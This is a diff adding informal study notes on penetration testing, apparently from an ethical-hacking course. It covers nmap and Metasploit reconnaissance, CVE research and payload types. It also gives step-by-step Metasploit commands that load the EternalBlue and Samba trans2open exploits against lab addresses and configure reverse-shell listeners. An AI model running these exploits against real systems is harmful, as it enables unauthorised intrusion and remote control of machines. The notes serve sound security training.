@@ -1,0 +1,179 @@
+Four Phases of System Auditing
+ - Reconnaissance - Gathering information about the target
+ - Research - Finding known vulnerabilities and exploits on our target
+ - Validation - Modifying the exploit code to validate vulnerabilities
+ - Reporting - Writing a report to share the results of the audit
+ 
+Elements Of Test Scope
+1. Test Summary - Provides a basic understanding of why the test is being conducted and what are the objectives of the test.
+2. Work Breakdown Sheet - Provides a high-level overview of all the tasks that need to be completed to execute the test. These can include scanning for service versions, researching vulnerabilities, validating vulnerabilities by executing exploits, scoring, and reporting findings.
+3. Rules for The Assessment - Defines what is allowed and what is not allowed during the test. These rules may include requirements for vulnerability impact, tools that can be used for the test, and trusted sources for research.
+
+The goal of reconnaissance is to collect and store information in an organized manner. We collect information about our target including:
+1. Open ports
+2. Services running
+3. Service version numbers
+4. Operating system being used
+
+Getting Started With Nmap
+------------------------
+Nmap is a popular tool that is used to gather information about open ports, services running on those ports, their versions, and the operating system being used by the target.
+Nmap has the Nmap Scripting Engine (NSE) which provides scripts that automate tasks related to gathering specific information, for example, finding valid usernames on an SSH Server. These scripts are written by other NSE users and shared with the community
+in the Kali linux
+type 
+nmap <target IP> # only scan tcp top 1000 port use switch -p wih port range -p0-65353
+nmap 10.10.10.15 -p0-65535
+always use tcp use tcp we can use -sT -sU (T - tcp, U udp), -sV (detect version numbers)
+nmap 10.10.10.15 -p0-65535 -sT -sU -sV
+- during nmap scan we can press spacebar or enter key, this makes nmap to display current running status
+
+Use -O to find the operating system
+ - nmap 10.10.10.15 -p0-65535 -sT -sU -sV -O
+ 
+To scan a specific port, we can use -p(port-number), select an appropriate script from /usr/share/nmap/scripts directory and use --script=
+nmap 10.10.10.15 -p139 -sT -sU -sV -O --script=smb-enum-shares
+ scripts are save in  /usr/share/nmap/scripts *.nse files)
+ 
+Reconnaissance With MSF
+-----------------------
+is a toolkit that includes hundreds of tools and a workspace for testing. It automatically creates and maintains a target database in the workspace.
+MSF can integrate with Nmap directly by replacing Nmap with db_nmap for scanning. All the scan results are automatically saved in the Metasploit target database of the selected workspace.
+Apart from the Nmap integration, Metasploit features more than 500 built-in scanners which can be used to gather specific information from multiple services and applications.
+Using Nmap and Metasploit-Framework, 
+----------------------------------
+initialize msf
+ 1. service postgresql start #Metasploit maintains all its data in Postgresql database so you can start the service using
+ 2. msfdb init               #Initialize the database and check it's configurations using msfdb init
+ 3. msfconsole               #Launch Metasploit console using msfconsole
+ 4. workspace -a udacity     #Create a workspace using workspace -a (workspace-name)
+ 5. workspace -a udacity     #Switch workspace using workspace udacity
+ 
+We can run Nmap commands within the Metasploit using db_nmap and the results will automatically get saved in the target database of the current workspace.
+ db_nmap -p- -O -sT -sU -sV 10.10.10.15
+ services or hosts command from msf console
+ 
+Using Auxiliary Modules in Metasploit-Framework
+----------------------------------------------
+We can do information gathering using the auxiliary modules. There are more than 500 scanners in Metasploit.
+
+Find a scanner by usingsearch type:auxiliary (keyword) and specifying the type as auxiliary:
+ search type:auxiliary smb
+ use auxiliary/scanner/smb/smb1 # this will use that auxiliary modules
+ show options # show the options needs to be configured for this auxiliary
+ set RHOST 10.10.10.15 # set value for options
+ run  # execute the scanner with the above options
+ 
+Researching vulnerabilities
+---------------------------
+1. Known: here it attract legal issue and this is the place we hit first
+2. Unknown
+Managing all known vulnerability is not easy and hence organizations use CVE: Common Vulnerability Exposure
+Important Elements of CVE
+ - Vulnerability Description: brief information about the vulnerability
+ - CVSS Vector: base and temporal score related information
+ - Products Affected: all of the affected products by the vulnerability
+ - Vulnerability Type: type of weakness
+ 
+Type Of Vulnerabilities
+ - Denial of Service (DOS) is a vulnerability that affects the availability of the system by crashing the services or applications, stopping processes, or increasing the system's workload.
+ - Execution (EXEC) is a vulnerability that allows an attacker to run running a command or code on the system.
+ - Memory Corruption/Overflows (MC/BO) generally occur due to improper handling of resources. These can indirectly affect CIA by leaving the system vulnerable to DOS or code execution attacks.
+ - Application-based vulnerabilities like XSS, CSRF, SQLI, etc. (We will study these in the next lesson)
+ 
+Three Types Of Exploit Codes
+ 1. Proof of concept / Analysis of vulnerability refers to incomplete exploits. These are often long and detailed articles describing the vulnerability. These can be used by experienced exploit writers to develop an exploit from scratch. They can also be used by an Ethical Hacker to manually send requests and execute the exploit in a step-by-step process.
+ 2. Public Exploits are community-driven and can be risky to use. They are typically shared as raw code that will need to be modified to work in the target environment.
+ 3. Commercial Exploits are developed by a reputable vendor. The vendors do a significant amount of research and testing in multiple environments so they are considered quite safe. A vendor may also be able to provide exact metrics on how the exploit can affect the CIA (Confidentiality, Availability, and Integrity) of the target system.
+ 
+research a cve:
+----------------
+1. Use the internet to search for related CVEs, e.g. samba 2.2.1a CVE
+2. Click on the link for CVE Details and look through the results for a CVE that meets the requirements:
+   CVE score: 10
+   Vulnerability type: EXEC Code Overflow
+   Commercial exploits are available
+3. CVE-2003-0201 meets the requirements
+4. Use the internet to search for exploits, e.g. CVE-2003-0201
+5. One of the results is from exploit-db. This meets the requirement of a public exploit. Go to (opens in a new tab)https://www.exploit-db.com/exploits/7(opens in a new tab) to see the details.
+6. Use the internet to search for exploits, e.g. CVE-2003-0201 analysis
+7. Find a link to the National Vulnerability Database and click on it: (opens in a new tab)https://nvd.nist.gov/vuln/detail/CVE-2003-0201(opens in a new tab)
+8. Explore the items in the References section to find a PoC/Analysis
+
+
+Executing Public Exploits
+-------------------------
+ - Modify the exploit according to your needs (eg: LHOST, LPORT, RHOST, RPORT) LHOST - attackers IP, RHOST traget IP
+ - Compile the raw code into an executable file
+ - Debug the code by looking after the errors and dependency issues
+ - Run the exploit on the target generaly running without parameter wil show usage details
+ - provide the details in command line and execute
+ 
+Process For Executing A Commercial Exploit
+------------------------------------------
+1. Search for an exploit using a keyword
+2. Load an exploit as a module
+3. Tune the exploit by modifying the options which are required
+4. Run the exploit and wait for- 
+Single vs. Staged Payloads
+ - The payload is the malicious code that is sent to the target system once a weakness has been exploited successfully. The payload may allow an attacker to control the system, take screenshots, record audio, and much more.
+ - If the payload code is sent all at once, It is called a single (also known as non-staged payload) and if the payload code is sent in parts through multiple stages, It is called a stager (or staged payload)
+ 
+Shell vs. Meterpreter Payload Types
+Shell is a simple payload that gives remote access to the system console. It will be a command prompt if the target is running Windows or a terminal if the target is running macOS or Linux.
+
+Meterpreter is a more advanced payload with built-in options that depend on the target machine. 
+ - The Windows Meterpreter provides the most features including taking screenshots, controlling the webcam, keylogging, recording using the microphone, accessing a system shell, escalating privileges to administrator-level, and many more.
+ 
+Bind vs. Reverse Connection
+The payload needs to establish a connection between the two machines to give the attacker access to the target machine.
+ - In a bind connection, the attacker's machine connects to the target's machine. This can be used when the target allows inbound connections in its firewall configurations.
+ - In a reverse connection, the target's machine connects back to the attacker's machine. This is helpful when the target allows only outbound connections in its firewall configurations.
+ 
+Using Metasploit
+----------------
+1. msfconsole
+2. search type:exploit eternalblue # shows list of items with index
+3. use 2
+4. show payloads # shows the payload
+5. set payload 208 # payload name with forward slash is stager and with underscore is single payload
+
+Using Metasploit Part, cont.
+-----------------------------
+Once we load the exploit code as well as the payload,we can check the available options by using the command "Show options"
+- show options
+- configure those which is not configures
+- set RHOST 10.10.10.20 # ip of the targe machine
+- set RPORT 445 # the port the service is running
+we may also needs to configure options fro the payload
+- set LHOST 0.0.0.0 # the listner for all available interfaces
+- set LPORT 123 # not a matter but a profession advice since it is used by NTP protocol and used by time servers so they leave this as open and hence best option to try
+- check # checks the target is exploidable and will be shown in console
+- exploit or run # to execute eploit
+sometime exploits is sucess but no service will be created so try exploit couple of time
+still no luck try different payload may instead of reverse connection try tcp binding
+the try different target port etc
+if success it will show meterpretter prompt, help will show the options available 
+even "shell" open a command prompt on target machine ( dos or bash)
+
+sometime msf will open the session and then close might be the payload is not compatible try diferent payload
+That firewall only allows outbound connections,which means that the target can connect with anyone.But no one can connect with the target.Here, the concept of bind versus reverse comes into play
+
+Exploiting CVE-2003-0201
+------------------------
+- msfconsole
+- search type:exploit trans2open
+- use exploit/linux/samba/trans2open
+
+Sharing Your Findings in A Report
+=================================
+1. Document Control
+2. Legal Disclaimer
+3. Table of Contents
+4. Executive Summary : high level summarry
+   - Observations and problem discovered
+   - proposed solutions
+5. A Glance Through Target Security Posture
+6. Testing Methodology
+7. Tools & Websites Used
+8. Detailed Technical Reports
+9. Appendices 
